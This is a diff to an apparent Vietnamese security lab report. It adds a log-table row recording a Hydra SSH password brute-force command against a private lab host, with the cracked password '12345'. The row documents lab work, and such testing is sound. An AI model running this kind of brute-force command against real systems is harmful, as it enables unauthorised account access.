@@ -75,3 +75,5 @@ Ngày thực hiện: 10/12/2026 (UTC+7).
 - Kali và Ubuntu đã được đồng bộ thời gian.
 - Múi giờ hiển thị: Asia/Ho_Chi_Minh (UTC+7).
 - Các nhật ký thu thập trước khi đồng bộ có thể bị sai lệch thời gian. Giữ nguyên timestamp gốc để bảo toàn dữ liệu thực nghiệm.
+
+| 18:33:02 | 18:33:10 | hydra -l testuser -P ~/pass_list.txt -t 4 ssh://192.168.56.101 | <IP Kali> | 192.168.56.101 | Brute Force SSH (16 lượt thử, bẻ khóa thành công: 12345) |
